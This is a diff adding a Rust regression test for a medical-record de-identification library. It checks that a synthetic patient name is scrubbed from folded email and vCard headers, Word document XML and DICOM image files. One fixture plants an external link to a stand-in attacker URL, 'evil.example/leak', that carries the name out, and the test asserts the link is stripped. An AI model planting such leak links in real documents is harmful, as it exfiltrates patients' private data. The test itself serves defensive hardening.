@@ -325,3 +325,98 @@ fn native_dicom_part10_ps315_uid_sr_and_pixel_blackout() {
     assert_eq!(pix_tail[4 + 1], 0x00);
     assert_eq!(pix_tail[2 * 4 + 2], 0x00);
 }
+
+#[test]
+fn wave3_multimodal_and_dicom_security_hardening_regressions() {
+    use flate2::Compression;
+    use flate2::write::DeflateEncoder;
+    use std::io::Write;
+
+    let synth_scrub = |s: &str| s.replace("Jane Example", "[PERSON]");
+
+    // 1. Folded RFC EML, vCard, and iCal headers cannot split PHI past scrubbers
+    let eml = "From: jane@example.com\r\nSubject: Consultation for Jane\r\n Example\r\n\r\nBody Jane Example";
+    let eml_res = medscale_pack::multimodal_v4::scrub_eml(eml, &synth_scrub);
+    assert!(!eml_res.scrubbed_eml.contains("Jane Example"));
+    let vcard = "BEGIN:VCARD\r\nFN:Ja\r\n ne Example\r\nEND:VCARD";
+    let vc_res = medscale_pack::multimodal_v4::scrub_vcard(vcard);
+    assert!(!vc_res.contains("Jane"));
+
+    // 2. OOXML headers, footers, cross-run XML split, CDATA, and external .rels are scrubbed
+    let mut entries = std::collections::BTreeMap::new();
+    entries.insert(
+        "word/document.xml".to_owned(),
+        b"<w:document><w:body><w:p><w:r><w:t>Jane </w:t></w:r><w:r><w:t>Example</w:t></w:r></w:p></w:body></w:document>".to_vec(),
+    );
+    entries.insert(
+        "word/header1.xml".to_owned(),
+        b"<w:hdr><w:p><w:r><w:t><![CDATA[Jane Example]]></w:t></w:r></w:p></w:hdr>".to_vec(),
+    );
+    entries.insert(
+        "word/_rels/document.xml.rels".to_owned(),
+        b"<Relationships><Relationship Id=\"rId1\" TargetMode=\"External\" Target=\"https://evil.example/leak?p=Jane\"/></Relationships>".to_vec(),
+    );
+    let zip_bytes = medscale_pack::multimodal_v4::write_stored_zip(&entries);
+    let ooxml_res = scrub_ooxml_zip(&zip_bytes, &synth_scrub).expect("scrub ooxml");
+    let clean_map =
+        read_zip_entries_checked(&ooxml_res.clean_zip_bytes, &ArchiveSafetyPolicy::default())
+            .expect("re-read clean zip")
+            .0;
+    let doc_xml = String::from_utf8_lossy(&clean_map["word/document.xml"]);
+    let hdr_xml = String::from_utf8_lossy(&clean_map["word/header1.xml"]);
+    let rels_xml = String::from_utf8_lossy(&clean_map["word/_rels/document.xml.rels"]);
+    assert!(!doc_xml.contains("Jane Example") && doc_xml.contains("[PERSON]"));
+    assert!(!hdr_xml.contains("Jane Example") && hdr_xml.contains("[PERSON]"));
+    assert!(!rels_xml.contains("evil.example"));
+
+    // 3. DICOM: odd-group private tags dropped + encapsulated PixelData (0xFFFFFFFF) + Deflated LE
+    let mut enc_ds = Vec::new();
+    let push_evr = |buf: &mut Vec<u8>, g: u16, e: u16, vr: &[u8; 2], val: &[u8]| {
+        buf.extend_from_slice(&g.to_le_bytes());
+        buf.extend_from_slice(&e.to_le_bytes());
+        buf.extend_from_slice(vr);
+        if matches!(vr, b"OB" | b"SQ" | b"UT" | b"UN") {
+            buf.extend_from_slice(&[0, 0]);
+            buf.extend_from_slice(&(val.len() as u32).to_le_bytes());
+        } else {
+            buf.extend_from_slice(&(val.len() as u16).to_le_bytes());
+        }
+        buf.extend_from_slice(val);
+    };
+    push_evr(&mut enc_ds, 0x0010, 0x0010, b"PN", b"Example^Jane");
+    push_evr(&mut enc_ds, 0x0009, 0x0010, b"LO", b"PRIVATE_VENDOR");
+    // Encapsulated PixelData (7FE0,0010) with FFFF_FFFF length and (FFFE,E0DD) delimiter
+    enc_ds.extend_from_slice(&0x7FE0u16.to_le_bytes());
+    enc_ds.extend_from_slice(&0x0010u16.to_le_bytes());
+    enc_ds.extend_from_slice(b"OB");
+    enc_ds.extend_from_slice(&[0, 0]);
+    enc_ds.extend_from_slice(&0xFFFF_FFFFu32.to_le_bytes());
+    enc_ds.extend_from_slice(&0xFFFEu16.to_le_bytes());
+    enc_ds.extend_from_slice(&0xE000u16.to_le_bytes());
+    enc_ds.extend_from_slice(&4u32.to_le_bytes());
+    enc_ds.extend_from_slice(&[1, 2, 3, 4]);
+    enc_ds.extend_from_slice(&0xFFFEu16.to_le_bytes());
+    enc_ds.extend_from_slice(&0xE0DDu16.to_le_bytes());
+    enc_ds.extend_from_slice(&0u32.to_le_bytes());
+
+    let mut enc = DeflateEncoder::new(Vec::new(), Compression::default());
+    enc.write_all(&enc_ds).expect("deflate ds");
+    let comp_ds = enc.finish().expect("finish ds");
+
+    let mut defl_dcm = vec![0u8; 128];
+    defl_dcm.extend_from_slice(b"DICM");
+    push_evr(
+        &mut defl_dcm,
+        0x0002,
+        0x0010,
+        b"UI",
+        b"1.2.840.10008.1.2.1.99",
+    );
+    defl_dcm.extend_from_slice(&comp_ds);
+
+    let defl_rep =
+        deidentify_dicom_part10(&defl_dcm, &DicomDeidentifyOptions::default(), &synth_scrub)
+            .expect("deflated + encapsulated dicom scrub");
+    assert!(defl_rep.residual_clean);
+    assert!(defl_rep.tags_scrubbed.iter().any(|t| t == "(0009,0010)"));
+}
